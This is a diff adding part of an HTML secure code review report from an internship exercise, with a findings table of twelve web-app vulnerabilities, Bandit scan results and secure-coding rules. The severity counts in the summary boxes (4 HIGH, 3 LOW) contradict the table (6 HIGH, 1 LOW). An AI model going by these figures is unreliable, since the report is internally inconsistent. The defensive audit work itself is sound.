+        <div class="detail-box detail-fix"><h4>Fix</h4>Bind to <code>127.0.0.1</code> in development. In production, put nginx or Apache in front as a reverse proxy. Use gunicorn as the WSGI server.</div>
+      </div>
+    </div>
+  </div>
+
+</section>
+</div>
+
+<hr class="div"/>
+
+<!-- SUMMARY TABLE -->
+<div class="wrap">
+<section class="section" id="summary">
+  <div class="section-label">Section 03</div>
+  <h2>Findings Summary</h2>
+  <p class="sub">All 12 vulnerabilities at a glance with OWASP classification and status.</p>
+
+  <div class="result-grid">
+    <div class="result-box"><div class="r-num c-red">4</div><div class="r-lbl">HIGH — Fixed ✓</div></div>
+    <div class="result-box"><div class="r-num c-orange">5</div><div class="r-lbl">MEDIUM — Fixed ✓</div></div>
+    <div class="result-box"><div class="r-num c-yellow">3</div><div class="r-lbl">LOW — Fixed ✓</div></div>
+    <div class="result-box"><div class="r-num c-green">0</div><div class="r-lbl">Remaining HIGH/MED</div></div>
+  </div>
+
+  <div class="card" style="padding:0;overflow:hidden;">
+    <table>
+      <thead>
+        <tr>
+          <th>#</th>
+          <th>Vulnerability</th>
+          <th>Severity</th>
+          <th>OWASP</th>
+          <th>CWE</th>
+          <th>Status</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>01</td><td>SQL Injection — Login</td><td><span class="badge sev-high">HIGH</span></td><td>A03 Injection</td><td>CWE-89</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>02</td><td>XSS — Search Endpoint</td><td><span class="badge sev-high">HIGH</span></td><td>A03 Injection</td><td>CWE-79</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>03</td><td>Command Injection — Ping</td><td><span class="badge sev-high">HIGH</span></td><td>A03 Injection</td><td>CWE-78</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>04</td><td>Path Traversal — File Read</td><td><span class="badge sev-medium">MEDIUM</span></td><td>A01 Broken Access</td><td>CWE-22</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>05</td><td>Weak Hashing — MD5</td><td><span class="badge sev-high">HIGH</span></td><td>A02 Crypto Failure</td><td>CWE-327</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>06</td><td>Insecure Deserialization — pickle</td><td><span class="badge sev-high">HIGH</span></td><td>A08 Insecure Deserialization</td><td>CWE-502</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>07</td><td>Hardcoded Credentials</td><td><span class="badge sev-medium">MEDIUM</span></td><td>A07 Auth Failures</td><td>CWE-259</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>08</td><td>Debug Mode in Production</td><td><span class="badge sev-medium">MEDIUM</span></td><td>A05 Misconfiguration</td><td>CWE-94</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>09</td><td>Sensitive Data in Error Responses</td><td><span class="badge sev-medium">MEDIUM</span></td><td>A09 Logging Failures</td><td>CWE-209</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>10</td><td>Missing CSRF Protection</td><td><span class="badge sev-medium">MEDIUM</span></td><td>A01 Broken Access</td><td>CWE-352</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>11</td><td>Missing Authentication — Admin</td><td><span class="badge sev-high">HIGH</span></td><td>A07 Auth Failures</td><td>CWE-306</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+        <tr><td>12</td><td>Server Bound to 0.0.0.0</td><td><span class="badge sev-low">LOW</span></td><td>A05 Misconfiguration</td><td>CWE-605</td><td><span class="badge sev-fixed">Fixed</span></td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+</div>
+
+<hr class="div"/>
+
+<!-- TOOLS -->
+<div class="wrap">
+<section class="section" id="tools">
+  <div class="section-label">Section 04</div>
+  <h2>Tools Used</h2>
+  <p class="sub">Static analysis tool and how it was run during this audit.</p>
+  <div class="two-col">
+    <div class="tool-card">
+      <h4>🔍 Bandit</h4>
+      <p>Python static analysis tool by PyCQA. Scans source code for known security issues using a rule database mapped to CWEs. Detected 10 issues in the vulnerable app.</p>
+      <div class="tool-cmd">bandit vulnerable_app.py</div>
+      <div style="margin-top:10px;font-size:.82rem;color:var(--muted)">
+        Result on vulnerable_app.py: <span style="color:var(--red)">2 HIGH · 4 MEDIUM · 4 LOW</span><br/>
+        Result on secure_app.py: <span style="color:var(--green)">0 HIGH · 0 MEDIUM · 3 LOW (info only)</span>
+      </div>
+    </div>
+    <div class="tool-card">
+      <h4>👁️ Manual Code Review</h4>
+      <p>Line-by-line inspection for logic flaws that static analyzers miss: missing auth checks, CSRF, unsafe deserialization patterns, and business logic issues.</p>
+      <div class="tool-cmd">cat vulnerable_app.py | grep -n "shell=\|pickle\|md5\|debug"</div>
+      <div style="margin-top:10px;font-size:.82rem;color:var(--muted)">
+        Caught: CSRF, missing auth, path traversal, data exposure, XSS — issues Bandit rated low or missed.
+      </div>
+    </div>
+  </div>
+</section>
+</div>
+
+<hr class="div"/>
+
+<!-- CONCLUSION -->
+<div class="wrap">
+<section class="section" id="conclusion">
+  <div class="section-label">Section 05</div>
+  <h2>Conclusion & Recommendations</h2>
+  <p class="sub">Key takeaways and secure coding practices to prevent these vulnerabilities.</p>
+  <div class="card" style="margin-bottom:14px">
+    <p style="font-size:.75rem;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--green);margin-bottom:14px;">Core Secure Coding Rules</p>
+    <table>
+      <tr><td style="width:30px;color:var(--green)">✓</td><td><strong>Never concatenate user input into SQL</strong> — always use parameterized queries</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Escape all output</strong> — use template engines that auto-escape by default</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Never use shell=True with user input</strong> — whitelist and pass as list</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Use bcrypt/argon2 for passwords</strong> — MD5/SHA1/SHA256 are not password hashes</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Never pickle untrusted data</strong> — use JSON with schema validation</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Store secrets in environment variables</strong> — never in source code</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Debug mode is always OFF in production</strong> — it is literal RCE</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Validate file paths</strong> — resolve and check against allowed base directory</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Add authentication decorators</strong> — every protected route must check session</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Use CSRF tokens</strong> — all state-changing forms need a random per-session token</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Log internally, respond generically</strong> — errors go to log files, not browsers</td></tr>
+      <tr><td style="color:var(--green)">✓</td><td><strong>Run Bandit on every commit</strong> — integrate static analysis into your CI pipeline</td></tr>
+    </table>
+  </div>
+  <div class="card">
+    <p style="font-size:.75rem;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--accent);margin-bottom:10px;">Bandit Re-Scan Result — secure_app.py</p>
+    <pre style="background:rgba(34,197,94,.05);border:1px solid rgba(34,197,94,.2);border-radius:8px;padding:14px 16px;font-size:.8rem;color:var(--green)">Total issues (by severity):
+    High:   0  ✓
+    Medium: 0  ✓
+    Low:    3  (informational — subprocess/pickle import warnings, expected)
+
+All critical and medium vulnerabilities resolved.</pre>
+  </div>
+</section>
+</div>
+
+<footer>
+  <strong>Secure Code Review Report</strong> — CodeAlpha Cybersecurity Internship, Task 3<br/>
+  Auditor: <strong>Saad Lodhi</strong> &nbsp;·&nbsp; Tool: Bandit + Manual Review &nbsp;·&nbsp; For educational purposes
+</footer>
+
+<script>
+  window.addEventListener('scroll', () => {
+    const p = window.scrollY / (document.body.scrollHeight - window.innerHeight) * 100;
+    document.getElementById('pbar').style.width = Math.min(p,100) + '%';
+  });
+</script>
+</body>
+</html>
